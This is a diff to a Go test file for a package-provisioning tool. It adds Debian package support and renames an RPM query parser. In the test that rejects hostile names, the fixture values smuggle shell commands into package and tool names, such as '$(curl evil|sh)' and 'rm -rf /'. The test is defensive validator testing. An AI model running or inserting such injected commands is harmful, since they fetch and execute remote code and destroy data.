@@ -59,7 +59,7 @@ func TestParseOSRelease(t *testing.T) {
 			if err != nil {
 				t.Fatalf("ParseOSRelease() unexpected error: %v", err)
 			}
-			if got != tc.want {
+			if !reflect.DeepEqual(got, tc.want) {
 				t.Errorf("ParseOSRelease() = %+v, want %+v", got, tc.want)
 			}
 		})
@@ -131,11 +131,11 @@ func TestValidateNamesReportsOffendingValue(t *testing.T) {
 	}
 }
 
-func TestParsePackageQuery(t *testing.T) {
+func TestParseRPMQuery(t *testing.T) {
 	t.Parallel()
 
 	out := "gcc\npackage ninja-build is not installed\nrsync\n"
-	satisfied, missing := ParsePackageQuery(out, []string{"gcc", "ninja-build", "rsync"})
+	satisfied, missing := ParseRPMQuery(out, []string{"gcc", "ninja-build", "rsync"})
 
 	if want := []string{"gcc", "rsync"}; !reflect.DeepEqual(satisfied, want) {
 		t.Errorf("satisfied = %v, want %v", satisfied, want)
@@ -151,6 +151,7 @@ func TestRequirementsFrom(t *testing.T) {
 	cfg := config.ProvisionConfig{
 		Enabled: true,
 		Fedora:  config.FedoraProvision{Packages: []string{"gcc", "rsync"}},
+		Debian:  config.DebianProvision{Packages: []string{"build-essential", "rsync"}},
 		Tools: map[string]config.ToolRequirement{
 			"uv": {Probe: "uv --version"},
 			"go": {},
@@ -161,7 +162,14 @@ func TestRequirementsFrom(t *testing.T) {
 	if err != nil {
 		t.Fatalf("RequirementsFrom() error: %v", err)
 	}
-	if want := []string{"gcc", "rsync"}; !reflect.DeepEqual(req.Packages, want) {
+	if want := []string{"gcc", "rsync"}; !reflect.DeepEqual(req.FedoraPackages, want) {
+		t.Errorf("FedoraPackages = %v, want %v", req.FedoraPackages, want)
+	}
+	if want := []string{"build-essential", "rsync"}; !reflect.DeepEqual(req.DebianPackages, want) {
+		t.Errorf("DebianPackages = %v, want %v", req.DebianPackages, want)
+	}
+	// Packages is the de-duplicated union across families, for reporting only.
+	if want := []string{"gcc", "rsync", "build-essential"}; !reflect.DeepEqual(req.Packages, want) {
 		t.Errorf("Packages = %v, want %v", req.Packages, want)
 	}
 	// Tool order must be deterministic despite the map source.
@@ -178,8 +186,9 @@ func TestRequirementsFromRejectsHostileNames(t *testing.T) {
 	t.Parallel()
 
 	tests := map[string]config.ProvisionConfig{
-		"package": {Fedora: config.FedoraProvision{Packages: []string{"gcc", "$(curl evil|sh)"}}},
-		"tool":    {Tools: map[string]config.ToolRequirement{"uv; rm -rf /": {}}},
+		"fedora package": {Fedora: config.FedoraProvision{Packages: []string{"gcc", "$(curl evil|sh)"}}},
+		"debian package": {Debian: config.DebianProvision{Packages: []string{"rsync", "curl; rm -rf /"}}},
+		"tool":           {Tools: map[string]config.ToolRequirement{"uv; rm -rf /": {}}},
 	}
 
 	for name, cfg := range tests {
